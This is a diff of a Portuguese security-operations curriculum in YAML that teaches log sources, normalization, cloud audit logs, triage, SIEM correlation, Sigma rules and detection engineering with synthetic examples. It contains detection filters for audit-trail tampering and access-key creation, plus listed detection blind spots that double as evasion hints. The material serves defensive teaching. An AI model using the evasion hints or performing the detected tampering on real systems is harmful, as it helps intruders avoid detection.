+    No Security, a mesma ação gera um 4732 (membro adicionado a grupo local de segurança): ele diz o quê, mas não com que linha de comando nem de que processo pai. O `ProcessGuid` é o que liga os eventos de um processo: o Windows reutiliza PIDs, o GUID não se repete. Com ele, o evento 1 se junta ao 3 (conexão de rede, desligado por padrão), ao 11 (arquivo criado) e ao 22 (consulta DNS) do mesmo processo. Os horários do Sysmon estão em UTC.
 
-    O que o Sysmon grava é decidido pela **configuração XML**: para cada tipo de evento, regras `include` ou `exclude` por campo, com condições como `is`, `contains`, `end with` e `image`; exclude vence include. Cada exclusão é um ponto cego escolhido, por isso a configuração (SwiftOnSecurity, sysmon-modular ou a sua) precisa ser lida e versionada.
+    Do Security, os IDs que você mais vai ler: 4624/4625 (logon e falha), 4688 (processo), 4720/4726 (conta criada e removida), 4728/4732 (membro em grupo global ou local), 4719 (política de auditoria alterada) e 1102 (log de auditoria limpo). O Appendix L da Microsoft classifica cada um por criticidade: High, como o 4719, merece investigação numa única ocorrência; Medium e Low, quando fogem da linha de base.
+
+    A armadilha está na **configuração XML** do Sysmon: regras `include` e `exclude` por campo, com condições como `is`, `contains` e `end with`, e exclude vence include. Cada exclusão é um ponto cego escolhido, então a configuração (SwiftOnSecurity, sysmon-modular ou a sua) precisa ser lida e versionada como código.
   misconceptions:
     - claim: O log Security do Windows já registra todo processo criado com a linha de comando.
       correction: O 4688 depende da política de auditoria, e a linha de comando de uma configuração adicional. Sem isso, o processo não aparece ou aparece sem argumentos; o Sysmon 1 traz a linha de comando quando instalado.
@@ -566,21 +606,25 @@
   section: logs-telemetry
   title: Logs de aplicação e web, normalização e retenção
   status: authored
-  objective: Configurar um access log estruturado (JSON) num servidor web, explicar o que cada campo prova e o que pode ser forjado (X-Forwarded-For, User-Agent), normalizar fontes diferentes para um esquema comum (ECS) e definir retenção com base em perguntas de investigação.
-  whyItMatters: Aplicação web é a superfície mais exposta da maioria das empresas, e o access log é muitas vezes o único registro de um ataque a ela. Log em texto livre quebra parsers; campos que o cliente controla enganam a investigação; nomes de campo diferentes em cada fonte obrigam a reescrever cada regra. Normalizar uma vez, na entrada, é o que faz uma regra servir para todas as fontes.
+  objective: Configurar um access log em JSON num servidor web, dizer o que cada campo prova e o que pode ser forjado, normalizar fontes diferentes para um esquema comum (ECS) e definir retenção a partir de perguntas de investigação.
+  whyItMatters: O access log costuma ser o único registro de um ataque à aplicação web, a superfície mais exposta da maioria das empresas. Se ele é texto livre, confia em campos que o cliente controla ou usa nomes diferentes em cada fonte, cada regra quebra ou precisa ser reescrita.
   prerequisites: [auth-log-sources, http-protocol, logs-metrics-traces]
   related: [input-validation, siem-search-correlation, cloud-audit-logs]
   explanation: |
-    O formato clássico é o **Combined Log Format**, herdado do Apache e usado como `combined` no nginx: `IP - usuário [data] "MÉTODO URI PROTOCOLO" status bytes "Referer" "User-Agent"`. É texto, e um parser precisa saber onde termina cada campo. Se o User-Agent tiver aspas, o servidor precisa escapá-las; o nginx decide como com o parâmetro `escape=default|json|none` do `log_format`. Com `escape=json` e um `log_format` que monta um objeto JSON, cada linha já chega estruturada.
+    Num access log, cada campo tem um dono diferente. `$remote_addr` é o outro lado da conexão TCP: o cliente não o forja, mas atrás de proxy ou balanceador ele é o IP do proxy. `X-Forwarded-For`, `User-Agent` e `Referer` são cabeçalhos que o cliente escreve como quiser; do XFF, só vale a entrada que o **seu** proxy acrescentou. `$status`, `$request_time` e `$body_bytes_sent` são medidos pelo servidor.
 
-    Cada campo tem um grau de confiança:
-    - `$remote_addr` é o IP do outro lado da conexão TCP, não forjável por quem envia o pedido. Atrás de um proxy reverso ou balanceador, porém, ele é o IP do proxy.
-    - `X-Forwarded-For`, `User-Agent` e `Referer` são cabeçalhos enviados pelo cliente: qualquer um escreve o que quiser. Só confie no X-Forwarded-For acrescentado pelo **seu** proxy, e saiba qual posição da lista ele ocupa.
-    - `$status`, `$request_time` e `$body_bytes_sent` são medidos pelo servidor.
+    O formato clássico, o **Combined Log Format** (`combined` no nginx), é texto: o parser precisa adivinhar onde termina cada campo, e um User-Agent com aspas ou quebra de linha pode enganá-lo. Com um `log_format ... escape=json` que monta um objeto, cada linha já chega estruturada. Falta **normalizar**: traduzir cada fonte para um contrato de campos comum, como o ECS (Elastic Common Schema), com horário em UTC. Saída observada do normalizador do exercício:
 
-    **Normalizar** é traduzir cada fonte para um contrato de campos comum. No **ECS** (Elastic Common Schema), o IP de origem é `source.ip`, o usuário `user.name`, o resultado `event.outcome`, o horário `@timestamp`; o **OCSF** propõe outro contrato, organizado em classes de evento. A regra "muitas falhas do mesmo IP" escrita sobre `source.ip` e `event.outcome: failure` funciona para sshd, nginx e uma API, desde que cada fonte tenha passado pelo normalizador. Horários vão para UTC em ISO 8601 na entrada.
+    ```bash
+    $ cat linha.json      # uma linha do log_format JSON do nginx
+    {"time":"2026-12-10T03:14:04-03:00","remote_addr":"192.0.2.10","request_uri":"/login?next=/admin","status":"401","http_x_forwarded_for":"203.0.113.9"}
+    $ python3 normaliza.py < linha.json
+    {"@timestamp": "2026-12-10T06:14:04Z", "source.ip": "192.0.2.10", "url.path": "/login", "http.response.status_code": 401, "event.outcome": "failure"}
+    ```
 
-    **Retenção** é uma decisão de investigação, não de disco: pergunte "quanto tempo depois um incidente costuma ser descoberto?" e "que pergunta vou querer responder sobre esse período?". O NIST SP 800-92 trata gestão de logs como processo da organização. E nunca registre senhas, tokens ou IDs de sessão (OWASP Logging Cheat Sheet): o log vira alvo.
+    O horário com fuso virou `@timestamp` em UTC, o 401 virou `event.outcome: failure`, e o XFF não virou `source.ip`: é declaração do cliente, não fato. Agora a regra "muitas falhas do mesmo IP", escrita sobre `source.ip` e `event.outcome`, serve para o nginx, o sshd e uma API, desde que todas as fontes passem pelo normalizador. O OCSF propõe outro contrato, organizado em classes de evento; o princípio é o mesmo.
+
+    Duas decisões fecham o tópico. **Retenção** é pergunta de investigação, não de disco: quanto tempo depois um incidente costuma ser descoberto, e o que você vai querer perguntar sobre aquele período? E há o que nunca entra no log: senhas, tokens e IDs de sessão (OWASP Logging Cheat Sheet), senão o log vira o próximo alvo.
   misconceptions:
     - claim: O IP no access log é sempre o do cliente.
       correction: Atrás de proxy ou balanceador, $remote_addr é o proxy. O IP do cliente vem no X-Forwarded-For, que o cliente também pode preencher; só vale a entrada que o seu proxy acrescentou.
@@ -655,26 +699,41 @@
   section: logs-telemetry
   title: Logs de auditoria em nuvem
   status: authored
-  objective: Explicar o que os logs de auditoria do plano de controle de uma nuvem registram (quem, que API, de onde, quando, resultado), o que fica de fora por padrão (data events, Data Access) e quanto custa ligar, e escrever três detecções sobre eventos de auditoria, como desligar a trilha ou criar chaves de acesso.
-  whyItMatters: Em nuvem não há disco nem rede para coletar do jeito tradicional; quase tudo é uma chamada de API. Se o log de auditoria não está ligado, guardado fora da conta e lido por alguém, um incidente com credencial vazada vira uma pergunta sem resposta. E o padrão de cada provedor deixa de fora justamente a leitura de dados.
+  objective: Ler um evento de auditoria do plano de controle de uma nuvem (quem, que API, de onde, quando, resultado), dizer o que fica de fora por padrão e quanto custa ligar, e escrever três detecções sobre esses eventos, como trilha desligada ou chave de acesso criada.
+  whyItMatters: Em nuvem quase tudo é chamada de API, e sem o log de auditoria ligado, guardado fora da conta e lido por alguém, um incidente com credencial vazada vira pergunta sem resposta. E o padrão de cada provedor deixa de fora justamente a leitura de dados.
   prerequisites: [web-app-logs-normalization, authorization]
   related: [containers-deployment, siem-search-correlation, incident-response-basics]
   explanation: |
-    Num provedor de nuvem, criar uma máquina, mudar uma permissão ou ler um objeto é uma **chamada de API**, e o log de auditoria registra cada chamada com o mesmo esqueleto: **quem** (identidade, papel, chave usada), **o quê** (o nome da operação e o serviço), **onde** (região, IP de origem, agente), **quando** e **resultado** (sucesso ou código de erro). É o equivalente ao 4624 + 4688 da nuvem.
+    Na nuvem, criar uma máquina, mudar uma permissão ou ler um objeto é uma **chamada de API**, e o log de auditoria registra cada chamada com o mesmo esqueleto: quem (identidade e chave), o quê (serviço e operação), de onde (região, IP), quando e com que resultado. Um registro do CloudTrail, da AWS, com valores sintéticos:
 
-    Na **AWS**, o CloudTrail tem três formas de registro:
-    - **Event history**: 90 dias de *management events* por região, imutável e sem custo, ligado ao criar a conta;
-    - **Trails**: entregam os eventos num bucket S3 (uma cópia dos management events sem custo do CloudTrail, mas com custo de armazenamento), opcionalmente para CloudWatch Logs e EventBridge;
-    - **CloudTrail Lake**: armazenamento consultável, cobrado.
-    *Data events* (por exemplo, leitura de objetos no S3) não vêm por padrão e são cobrados.
+    ```json
+    {
+      "eventTime": "2026-12-10T06:20:13Z",
+      "eventSource": "cloudtrail.amazonaws.com",
+      "eventName": "StopLogging",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "203.0.113.45",
+      "userIdentity": {"type": "IAMUser", "userName": "ci-deploy",
+                       "accessKeyId": "AKIAIOSFODNN7EXAMPLE"},
+      "requestParameters": {"name": "trilha-org"},
+      "readOnly": false
+    }
+    ```
 
-    No **Google Cloud**, os Cloud Audit Logs têm quatro tipos: **Admin Activity** e **System Event**, sempre gravados e impossíveis de desligar; **Data Access**, desligado por padrão (exceto BigQuery); **Policy Denied**, gerado por padrão.
+    Os arquivos de uma trilha trazem `{"Records": [...]}`; com `jq -c '.Records[]'` vira um evento por linha, e a detecção é um filtro (saída sobre três eventos sintéticos):
 
-    O padrão é igual nos dois: **mudanças de configuração ficam registradas; leitura de dados, não**. Um vazamento por leitura de bucket pode não deixar rastro se ninguém ligou os eventos de dados.
+    ```bash
+    $ jq -r 'select(.eventName | IN("StopLogging", "DeleteTrail", "CreateAccessKey"))
+        | [.eventTime, .eventName, .userIdentity.userName, .sourceIPAddress] | join(" ")' eventos.jsonl
+    2026-12-10T06:20:13Z StopLogging ci-deploy 203.0.113.45
+    2026-12-10T06:21:40Z CreateAccessKey ci-deploy 203.0.113.45
+    ```
 
-    Detecções clássicas sobre auditoria de nuvem, que valem como primeiras regras: desligar ou apagar a trilha de auditoria; login no console com a conta raiz; criação de nova chave de acesso para um usuário; mudança de política que dá acesso público; chamadas negadas em sequência de uma mesma identidade (alguém testando permissões). Como no resto do ramo, cada uma tem falsos positivos de automação legítima que precisam de contexto.
+    Desligar a trilha e criar uma chave de acesso logo depois, da mesma identidade, é o tipo de sequência que vale acordar alguém. Mas `ci-deploy` pode ser automação legítima: a triagem pergunta se havia mudança aprovada e se o IP é o do pipeline.
 
-    Custo é parte da segurança aqui: ligue só o que alguém vai ler, numa conta pessoal de estudo use o Event history (gratuito) e apague o que criou ao terminar.
+    O que fica de fora importa tanto quanto o que entra. Na AWS, o **Event history** guarda 90 dias de management events por região, sem custo; trilhas entregam cópias num bucket S3; data events (como a leitura de objetos do S3) não vêm por padrão e são cobrados. No Google Cloud, Admin Activity e System Event são sempre gravados, Data Access vem desligado (exceto no BigQuery) e Policy Denied vem ligado. O padrão é o mesmo: mudança de configuração fica registrada, leitura de dados não, e um vazamento por leitura de bucket pode não deixar rastro.
+
+    Guarde a cópia da trilha fora da conta monitorada, porque quem tem privilégio nela pode parar a trilha, e ligue só o que alguém vai ler: aqui, custo é parte da segurança.
   misconceptions:
     - claim: O log de auditoria da nuvem registra todo acesso a dados.
       correction: Por padrão registra o plano de controle (configuração). Leitura de objetos e dados exige data events (AWS) ou Data Access (Google Cloud), que são opcionais e cobrados.
@@ -753,19 +812,21 @@
   related: [logs-metrics-traces, secrets-threat-modeling]
   mathThreads: [probability]
   explanation: |
-    Um **alerta** é a saída de uma regra aplicada a eventos. "Cinco ou mais falhas do mesmo IP em 60 segundos" é uma regra com dois parâmetros: limite (N) e janela (W). Baixar N ou aumentar W pega mais ataques lentos e gera mais **falsos positivos**; o contrário deixa passar **falsos negativos**. A estratégia DET0463 do MITRE documenta exatamente esses campos ajustáveis (janela de tempo, limite de falhas, IPs a ignorar).
+    Um **alerta** é a saída de uma regra: "5 ou mais falhas do mesmo IP em 60 segundos" tem um limite (N) e uma janela (W). Baixar N ou alargar W pega ataques lentos e gera mais falsos positivos; o contrário deixa passar falsos negativos. E a **taxa de base** manda: se 1 em 1.000 janelas é ataque e a regra acerta 99% dos ataques, mas dispara em 1% das janelas normais, a cada 1.000 janelas saem cerca de 0,99 alerta verdadeiro e 9,99 falsos. Por isso a triagem existe, e ela começa voltando ao evento bruto e pivotando (log sintético):
 
-    A taxa de base manda no resultado. Se 1 em cada 1.000 janelas suspeitas é ataque real e a regra acerta 99% dos ataques mas também dispara em 1% das janelas normais, a maioria dos alertas será falso positivo: cerca de 0,99 alerta verdadeiro para 9,99 falsos a cada 1.000 janelas. Por isso a triagem existe.
+    ```bash
+    $ grep -c 'Failed password for carol from 198.51.100.23' auth.log
+    5
+    $ grep -E 'Accepted .* from 198\.51\.100\.23|sudo: .*carol' auth.log
+    2026-11-02T22:41:31-03:00 web02 sshd[3127]: Accepted password for carol from 198.51.100.23 port 52033 ssh2
+    2026-11-02T22:42:02-03:00 web02 sudo:    carol : TTY=pts/1 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/id
+    ```
 
-    Uma triagem útil segue a mesma sequência:
-    1. **Voltar ao bruto.** Reabra os eventos que dispararam o alerta e confirme que a regra viu o que diz ter visto.
-    2. **Linha do tempo.** Ordene tudo por horário **normalizado para UTC**. Misturar o horário local de um servidor com o UTC de outro inventa ou esconde sequências.
-    3. **Pivô.** A pergunta central num brute force é: houve **sucesso depois das falhas**, do mesmo IP ou para a mesma conta? E o que aconteceu depois do sucesso (sessão aberta, sudo, novas conexões)?
-    4. **Contexto.** O IP é conhecido (VPN da empresa, jump host)? A conta existe, é privilegiada, costuma logar a essa hora e dessa origem?
-    5. **Classificação.** É **verdadeiro positivo** (ataque), **positivo benigno** (a regra acertou, mas a atividade é legítima, como um usuário que esqueceu a senha) ou **falso positivo** (a regra errou, por exemplo um parser que contou a mesma linha duas vezes)? Dê também a severidade.
-    6. **Registro.** Escreva a hipótese, as evidências (linhas brutas e consultas usadas), o que foi verificado, a decisão e o próximo passo.
+    A pergunta central num brute force é essa: houve **sucesso depois das falhas**, do mesmo IP ou para a mesma conta, e o que veio depois (sessão, `sudo`, novas conexões)? Aqui houve as duas coisas. Repare no fuso: 22:41 em `-03:00` é 01:41 UTC do dia seguinte. Juntar isso sem converter com uma fonte em UTC, como a VPN, esconde a sequência ou inventa outra.
 
-    Uma triagem que termina em "verdadeiro positivo" vira incidente e segue para a resposta. Uma que termina em "positivo benigno" vira ajuste da regra.
+    O contexto decide a classificação. Se 198.51.100.23 é a saída da VPN da empresa e carol confirma que errou a senha, é **positivo benigno**: a regra acertou o padrão e a atividade é legítima, o que pede uma exceção documentada. Se ninguém reconhece o acesso, é **verdadeiro positivo** e vira incidente. Já o **falso positivo** é a regra ou o parser errando, como uma linha contada duas vezes, e pede correção da regra.
+
+    Termine com um registro que outra pessoa possa revisar: a hipótese, as linhas brutas e as consultas usadas, o que foi verificado, a decisão com severidade e o próximo passo.
   misconceptions:
     - claim: Muitas falhas de login de um IP já são um incidente.
       correction: São um evento adverso que precisa de triagem. Brute force contra SSH exposto é ruído constante; o que muda a gravidade é um sucesso depois das falhas ou uma conta privilegiada como alvo.
@@ -842,29 +903,31 @@
   section: detection
   title: SIEM, consultas e correlação
   status: authored
-  objective: Escrever consultas que filtram, agregam por janela de tempo e correlacionam eventos de fontes diferentes por uma chave (IP, usuário, host), primeiro em SQL sobre os eventos normalizados do lab e depois na linguagem de um SIEM, e explicar por que o intervalo de tempo e a ordem dos eventos fazem parte da consulta.
+  objective: Escrever consultas que filtram, agregam por janela de tempo e correlacionam fontes diferentes por uma chave (IP, usuário, host), primeiro em SQL sobre os eventos normalizados do lab e depois na linguagem de um SIEM, e explicar por que o intervalo de tempo e a ordem dos eventos fazem parte da consulta.
   whyItMatters: Um SIEM é, por baixo, um banco de eventos com uma linguagem de consulta e um agendador. Quem entende a consulta como filtro, agregação e junção por janela de tempo escreve detecções que funcionam em qualquer ferramenta; quem só decora a interface de uma não consegue explicar por que a correlação dele perde eventos que chegam atrasados.
   prerequisites: [alert-triage, web-app-logs-normalization]
   related: [joins-aggregation, sigma-detection-rules, logs-metrics-traces]
   mathThreads: [probability]
   explanation: |
-    Um SIEM faz quatro coisas: **ingere** (com parsing na entrada, ou guardando o bruto e extraindo campos na hora da busca, como a Splunk faz), **indexa** por tempo, **consulta** e **agenda** consultas que viram alertas.
+    Um SIEM é um banco de eventos indexado por tempo, com uma linguagem de consulta e um agendador: ele ingere (com parsing na entrada, ou guardando o bruto e extraindo campos na hora da busca, como a Splunk faz), indexa, consulta e roda consultas agendadas que viram alertas. Quase toda detecção tem a mesma forma: **intervalo de tempo**, filtro, agregação por janela, limiar e, às vezes, **correlação**, que é juntar eventos pela mesma chave dentro de uma janela. É SQL com tempo, e os eventos normalizados do lab cabem num SQLite (`unixepoch` pede a versão 3.38 ou mais nova):
 
-    Quase toda consulta de detecção tem a mesma forma:
-    1. **intervalo de tempo** (os últimos 15 minutos, ontem inteiro): é parte da consulta, e mudar o intervalo muda o resultado;
-    2. **filtro** (`event.outcome = failure AND event.category = authentication`);
-    3. **agregação por janela** (`count by source.ip` em baldes de 1 minuto);
-    4. **limiar** (`count >= 5`);
-    5. opcionalmente, **correlação**: juntar o resultado com eventos de outra fonte pela mesma chave dentro de outra janela ("falhas do IP X seguidas de sucesso do mesmo IP em até 5 minutos", ou "falha no SSH e, depois, `sudo` do mesmo usuário").
+    ```sql
+    -- falhas seguidas de sucesso do mesmo IP em até 5 minutos
+    SELECT s.ip, s.usr, s.ts AS sucesso, count(*) AS falhas_antes
+    FROM ev s JOIN ev f
+      ON f.ip = s.ip AND f.outcome = 'failure'
+     AND unixepoch(s.ts) - unixepoch(f.ts) BETWEEN 1 AND 300
+    WHERE s.outcome = 'success'
+    GROUP BY s.ip, s.ts
+    HAVING count(*) >= 5;
+    -- 203.0.113.45|alice|2026-12-10T06:16:05Z|6
+    ```
 
-    É SQL com tempo. No lab, os eventos normalizados em JSON Lines cabem num SQLite: `json_extract` tira os campos, `GROUP BY` com o horário truncado faz a janela e um `JOIN` com condição de tempo faz a correlação. Na SPL da Splunk, os mesmos passos aparecem como busca, `bin`, `stats` e comparação; no Wazuh, como regras com frequência e janela.
+    O `JOIN` com condição de tempo é a correlação, e o `GROUP BY` com `HAVING` é o limiar. Na saída observada sobre nove eventos sintéticos, 198.51.100.7, com uma falha e um sucesso, não passa. Na SPL da Splunk os mesmos passos aparecem como busca, `bin`, `stats` e comparação; no Wazuh, como regras com frequência e janela. A lógica é sua em qualquer ferramenta.
 
-    Três detalhes derrubam correlações:
-    - **eventos atrasados**: uma consulta agendada a cada 5 minutos sobre os últimos 5 minutos perde o evento que chegou com 6 minutos de atraso. Por isso consultas usam janelas sobrepostas ou um atraso proposital;
-    - **horário do evento x horário de ingestão**: o SIEM guarda os dois; a janela deve usar o horário do evento, e o atraso entre eles é uma métrica de saúde;
-    - **chaves sujas**: o mesmo usuário como `alice`, `ALICE` e `CORP\alice` quebra o JOIN. Normalização de novo.
+    Quatro detalhes derrubam correlações. Eventos atrasados: uma consulta agendada a cada 5 minutos sobre os últimos 5 perde o evento que chegou com 6 de atraso; use janelas sobrepostas e deduplique o alerta. Horário do evento e de ingestão: o SIEM guarda os dois, a janela usa o do evento, e a diferença entre eles é métrica de saúde. Chaves sujas: `alice`, `ALICE` e `CORP\alice` quebram o JOIN, e o remédio é normalizar na entrada. Baldes fixos: cinco falhas entre 06:14:58 e 06:15:03 caem em dois baldes de 1 minuto, e nenhum passa do limiar.
 
-    Para treinar em escala, o **Boss of the SOC** da Splunk publica datasets pré-indexados (o v3 tem 320 MB, licença CC0) com perguntas e respostas; ele exige o Splunk Enterprise e add-ons em versões específicas.
+    Para treinar em escala, o Boss of the SOC da Splunk publica datasets com perguntas e respostas (o v3 tem 320 MB, licença CC0), mas exige o Splunk Enterprise com add-ons em versões específicas.
   misconceptions:
     - claim: Correlação é uma função mágica do SIEM.
       correction: É uma junção por chave dentro de uma janela de tempo, que você pode escrever em SQL. O SIEM a agenda e a escala, mas as escolhas de chave e janela são suas.
@@ -939,24 +1002,36 @@
   section: detection
   title: Regras Sigma
   status: authored
-  objective: Ler e escrever regras Sigma (logsource, seleções, condição, falsos positivos, nível e tags do ATT&CK), avaliar à mão se uma regra casa um evento, testá-la contra eventos sintéticos positivos e negativos e convertê-la com o sigma-cli, verificando se os nomes de campo batem com o seu pipeline.
-  whyItMatters: Sigma é o formato aberto que permite escrever uma detecção uma vez e convertê-la para o SIEM da vez, e o repositório da SigmaHQ é a maior biblioteca pública de detecções. Mas uma regra é um contrato com a fonte de log; se o seu parser chama o campo de outro nome, a regra converte sem erro e nunca dispara. Saber ler, testar e converter evita essa cegueira silenciosa.
+  objective: Ler e escrever regras Sigma, avaliar à mão se uma regra casa um evento, testá-la com eventos positivos e negativos e convertê-la com o sigma-cli, verificando se os nomes de campo batem com o seu pipeline.
+  whyItMatters: Sigma permite escrever uma detecção uma vez e convertê-la para o SIEM da vez, e a SigmaHQ mantém a maior biblioteca pública delas. Mas se o seu parser chama um campo por outro nome, a regra converte sem erro e nunca dispara; saber ler, testar e converter evita essa cegueira silenciosa.
   prerequisites: [siem-search-correlation, linux-audit-telemetry]
   related: [attack-defend-frameworks, detection-engineering-hunting, windows-event-sysmon]
   mathThreads: [logic]
   explanation: |
-    Uma regra Sigma é um YAML com três partes:
-    - **logsource**: de onde vêm os eventos (`product: linux`, `service: auditd`; ou `category: process_creation`, `product: windows`). É o que o conversor usa para escolher índice e mapeamento de campos.
-    - **detection**: seleções nomeadas e uma `condition`. Dentro de uma seleção, **chaves de um dicionário se combinam com E** e **valores numa lista se combinam com OU**. Uma seleção pode ser também uma lista de palavras-chave procuradas na mensagem inteira. A condição combina seleções: `selection and not filter`, `1 of selection_*`, `all of selection_*`.
-    - **metadados**: title, id, status, description, references, author, date, `falsepositives` (para quem tria; os conversores não leem), `level` e `tags` como `attack.t1136.001`.
+    Uma regra Sigma é um contrato com a fonte de log, escrito em YAML: `logsource` diz de onde vêm os eventos e `detection` diz o que procurar neles. Os conversores usam o logsource para escolher índice e mapeamento de campos; a lógica fica nas seleções. Esta é uma versão reduzida da regra Password Policy Discovery - Linux, da SigmaHQ (a original também observa a leitura de arquivos como `/etc/login.defs`):
 
-    Duas regras reais da SigmaHQ servem de modelo no lab:
-    - **Password Policy Discovery - Linux** (`service: auditd`): `selection_files` casa registros `type: PATH` com `name` em `/etc/login.defs`, `/etc/pam.d/...`; `selection_chage` casa `type: EXECVE` com `a0: chage` e `a1` em `--list` ou `-l`; `selection_passwd` casa `a0: passwd` com `a1` em `-S` ou `--status`; a condição é `1 of selection_*`. São exatamente os campos que o seu `ausearch` mostrou.
-    - **Privileged User Has Been Created** (log de autenticação): palavras-chave `new user` E (`GID=0,` ou `UID=0,` ou `GID=10,` ou `GID=27,`), com `condition: all of selection_*`. É a linha do `useradd` que você gerou em attack-defend-frameworks.
+    ```yaml
+    title: Password Policy Discovery - Linux (versão reduzida)
+    logsource:
+      product: linux
+      service: auditd
+    detection:
+      selection_chage:
+        type: EXECVE
+        a0: chage
+        a1: ['--list', '-l']
+      selection_passwd:
+        type: EXECVE
+        a0: passwd
+        a1: ['-S', '--status']
+      condition: 1 of selection_*
+    ```
 
-    A **conversão** é feita pelo pySigma, via `sigma-cli`: um **backend** gera a linguagem do destino e **processing pipelines** traduzem nomes de campo genéricos para os do destino (`sigma convert -t <backend> -p <pipeline> regra.yml`). Se o seu pipeline de logs chama `a0` de `process.args[0]`, ou o `type` de `auditd.message_type`, você precisa de um pipeline que faça esse mapeamento, ou a consulta gerada procura campos que não existem.
+    Dentro de uma seleção, **chaves de um dicionário se combinam com E** e **valores de uma lista, com OU**. O registro `type=EXECVE a0="chage" a1="-l" a2="alice"` casa `selection_chage`: o tipo bate, o `a0` bate e o `a1` está na lista. Já `chage -d 0 alice` tem `a1="-d"` e não casa. A condição combina seleções: `1 of selection_*` basta uma, `all of selection_*` exige todas, e `selection and not filter` exclui um caso conhecido. Também existe seleção por palavras-chave, procuradas na mensagem inteira.
 
-    Por isso toda regra precisa de **teste**: pelo menos um evento positivo (deve casar) e um negativo parecido (não deve), guardados junto da regra. As regras da SigmaHQ estão sob a Detection Rule License 1.1, que exige manter a atribuição.
+    Os metadados completam a regra: title, id, status, description, references, author, date, `level`, `tags` como `attack.t1201` e `falsepositives`, que é documentação para quem tria e nenhum conversor lê.
+
+    A armadilha mora na conversão. O `sigma-cli` (pySigma) usa um backend para gerar a linguagem do SIEM e processing pipelines para traduzir nomes de campo: `sigma convert -t <backend> -p <pipeline> regra.yml`. Se o seu pipeline de logs chama `a0` de `process.args[0]`, a conversão sai sem erro e a consulta procura um campo que não existe: a regra nunca dispara e ninguém percebe. Por isso cada regra precisa de **teste**: um evento positivo, que deve casar, e um negativo parecido, que não deve, guardados junto dela. As regras da SigmaHQ estão sob a Detection Rule License 1.1, que exige manter a atribuição.
   misconceptions:
     - claim: Se o sigma-cli converteu sem erro, a regra funciona no meu SIEM.
       correction: A conversão só traduz sintaxe. Se os nomes de campo do seu pipeline não batem com os do backend, a consulta nunca casa. Só um evento de teste prova que funciona.
@@ -1032,27 +1107,30 @@
   section: detection
   title: Detection engineering e threat hunting
   status: authored
-  objective: Conduzir uma detecção pelo ciclo hipótese, verificação de dados, regra, teste com dados sintéticos, implantação, medição e ajuste, documentá-la no formato ADS (Alerting and Detection Strategy) e fazer uma caçada guiada por hipótese que termine em achado, em detecção nova ou em lacuna de visibilidade registrada.
-  whyItMatters: Regras sem dono, sem teste e sem documentação apodrecem; em meses ninguém sabe por que existem, quantos falsos positivos dão ou que ponto cego aceitaram. Tratar detecção como software, com ciclo de vida, testes e revisão, é o que faz o SOC melhorar com o tempo. A caçada é como se descobre o que as regras ainda não veem.
+  objective: Levar uma detecção pelo ciclo hipótese, dados, regra, teste, implantação, medição e ajuste, documentá-la no formato ADS (Alerting and Detection Strategy) e conduzir uma caçada guiada por hipótese que termine em achado, detecção nova ou lacuna de visibilidade registrada.
+  whyItMatters: "Regras sem dono, teste e documentação apodrecem: em meses ninguém sabe por que existem, quanto ruído dão ou que ponto cego aceitaram. Tratar detecção como software faz o SOC melhorar com o tempo, e a caçada descobre o que as regras ainda não veem."
   prerequisites: [sigma-detection-rules, attack-defend-frameworks]
   related: [alert-triage, siem-search-correlation, incident-reporting-playbooks]
   mathThreads: [probability]
   explanation: |
-    **Detection engineering** é desenvolver detecções como produto:
-    1. **Hipótese**: um comportamento, de preferência alto na Pyramid of Pain, ligado a uma técnica do ATT&CK ("contas locais criadas com grupo privilegiado fora da janela de mudança").
-    2. **Verificação de dados**: a telemetria existe, chega e tem os campos? (o inventário do lab responde).
-    3. **Regra**: em Sigma ou na linguagem do SIEM.
-    4. **Teste**: eventos sintéticos positivos e negativos, reproduzíveis; idealmente rodados automaticamente a cada mudança (detection as code: regras e testes no Git, testes no CI).
-    5. **Implantação** e **medição**: alertas por dia, fração de verdadeiros positivos, tempo de triagem.
-    6. **Ajuste**: cada exclusão com justificativa e dono; e **aposentadoria** quando a regra não paga o custo.
+    **Detection engineering** trata detecção como software: hipótese, verificação de que os dados existem e têm os campos, regra, teste com eventos sintéticos, implantação, medição (alertas por dia, fração de verdadeiros positivos, tempo de triagem) e ajuste, até a aposentadoria quando a regra não paga o custo. Em detection as code, regras e testes vivem no Git e rodam no CI a cada mudança. O teste é um arquivo versionado ao lado da regra:
 
-    O framework **ADS** da Palantir fixa a documentação de cada detecção em nove seções: Goal, Categorization, Strategy Abstract, Technical Context, **Blind Spots and Assumptions**, False Positives, Validation, Priority e Response. As seções de pontos cegos e de validação são as que mais faltam nas regras do mundo real.
+    ```yaml
+    # testes/conta-local-privilegiada.yaml
+    regra: conta-local-privilegiada   # linha "new user" com GID privilegiado
+    tecnica: attack.t1136.001
+    positivos:
+      - "useradd[812]: new user: name=svc-bkp, UID=1002, GID=27, home=/home/svc-bkp, shell=/bin/bash, from=/dev/pts/1"
+    negativos:
+      - "useradd[815]: new user: name=estag, UID=1003, GID=1003, home=/home/estag, shell=/bin/bash, from=/dev/pts/1"
+    pontos_cegos:   # vão para Blind Spots and Assumptions do ADS
+      - "useradd -G sudo ou usermod -aG sudo: a linha é add 'svc-bkp' to group 'sudo'"
+      - "conta escrita direto em /etc/passwd, sem useradd: não há linha nenhuma"
+    ```
 
-    **Threat hunting** é a busca proativa pelo que as regras não pegam. Também parte de uma hipótese ("algum processo do servidor web está abrindo shells?"), mas a saída é uma de três: um **achado** (vira incidente), uma **detecção nova** (o padrão encontrado vira regra) ou uma **lacuna de visibilidade** (não havia dado para responder). Duas técnicas simples rendem muito:
-    - **contagem de pilha / cauda longa**: agrupe por algo (executável, processo pai, User-Agent, destino) e olhe os **menos frequentes**; o raro numa frota grande merece explicação;
-    - **linha de base**: compare com o que é normal (o pôster Hunt Evil da SANS mostra o normal de um host Windows).
+    O positivo prova que a regra dispara, o negativo prova que ela não é larga demais, e os pontos cegos dizem o que ela não vê. As linhas seguem o formato do `useradd` e do `usermod` do shadow-utils: o GID da linha `new user` é só o grupo primário (27 é o sudo no Debian e no Ubuntu), então quem entra no sudo como grupo suplementar escapa. O framework **ADS** da Palantir fixa nove seções para documentar cada detecção (Goal, Categorization, Strategy Abstract, Technical Context, Blind Spots and Assumptions, False Positives, Validation, Priority e Response); pontos cegos e validação são as que mais faltam no mundo real.
 
-    A matemática da taxa de base, vista em alert-triage, volta aqui: uma regra com 1% de falso positivo sobre milhões de eventos por dia afoga a equipe. Medir é parte da regra.
